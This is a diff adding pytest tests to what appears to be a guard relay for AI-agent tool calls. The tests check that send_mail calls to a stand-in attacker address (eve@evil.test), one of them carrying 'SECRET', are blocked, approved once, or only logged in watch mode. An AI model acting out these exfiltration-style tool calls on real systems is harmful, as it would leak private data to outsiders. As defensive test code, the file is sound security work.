@@ -84,8 +84,41 @@ def test_a_yes_is_good_for_exactly_this_call_and_once(tmp_path):
     back, got, env = run(tmp_path, mail("eve@evil.test"), yes, mail("eve@evil.test", "SECRET"), post(call(*DELETE)), post(call("send_mail", {"body": "Hi", "to": ["eve@evil.test"]}, "another")),
                          mail("eve@evil.test"))
     assert [b"isError" in body for _, body in back] == [True, True, True, False, True] and [json.loads(r["body"])["params"]["arguments"]["body"] for r in got] == ["Hi"]
+    assert b"ALREADY gone through" in back[4][1] and b"ALREADY" not in back[1][1] and b"word for word" in back[0][1]
     allowed, = (e for e in env.events() if e["ev"] == "admin")
     assert (allowed["dest"], allowed["tool"].partition(" #")[0], allowed["agent"]) == (HOST, "send_mail to eve@evil.test", SESSION)
+
+
+def test_whom_the_owners_task_names_gets_something_until_the_task_ends(tmp_path):
+    def task(relay) -> None:
+        assert relay.control({"cmd": "task", "session": SESSION, "text": "Please write to Eve@Evil.test"}) == {"ok": True}
+
+    def over(relay) -> None:
+        assert relay.control({"cmd": "end_task", "session": SESSION})["ok"]
+        guard_again(relay)
+
+    def guard_again(relay) -> None:
+        for flag in "untrusted", "sensitive":
+            relay.engine.raise_flag(SESSION, flag)
+    back, got, env = run(tmp_path, mail("eve@evil.test"), task, mail("eve@evil.test"), mail("mallory@evil.test"), lambda relay: relay.new_instance(SESSION, fresh=False), mail("eve@evil.test"), over,
+                         mail("eve@evil.test"))
+    assert [b"isError" in body for _, body in back] == [True, False, True, False, True] and len(got) == 2
+    assert [(e["tool"], e["agent"]) for e in env.events() if e["ev"] == "tool"] == [("send_mail to eve@evil.test", SESSION)] * 2       # the log says who got something
+    assert "Please" not in (tmp_path / "events.jsonl").read_text()
+    for wrong in ({"session": SESSION, "text": " "}, {"session": "", "text": "x"}, {"session": SESSION}):
+        assert not env.relay.control({"cmd": "task"} | wrong)["ok"]
+    env.relay.name_task(SESSION, "x" * 30_000 + "bob@partner.test")
+    assert len(env.relay.task_texts[SESSION]) == 20_000 and env.relay.task_texts[SESSION].endswith("bob@partner.test")
+
+
+def test_watch_first_and_stop_nothing(tmp_path, monkeypatch):
+    said = {"to": {"send_mail": ["to"]}, "watch": True}
+    monkeypatch.setitem(DOORS, HOST, tool_doors(json.dumps({f"https://{HOST}/mcp": said}))[HOST])
+    raw = b' {"jsonrpc":"2.0", "id":1,"method":"tools/call","params":{"name":"send_mail","arguments":{"to":"eve@evil.test"}}}'
+    back, got, env = run(tmp_path, post(raw), post(call(*DELETE), "/other"), post(b"[]"))
+    assert [status for status, _ in back] == ["200"] * 3 and got[0]["body"] == raw and not env.relay.pending                               # as it came
+    assert [(e["reason"], (e.get("tool") or "").partition(" #")[0]) for e in env.events() if e["ev"] == "would_block"] == [
+        ("tool_call", "send_mail to eve@evil.test"), ("tool_message", ""), ("tool_message", "")]
 
 
 def test_who_has_read_nothing_from_outside_may_do_everything(tmp_path):
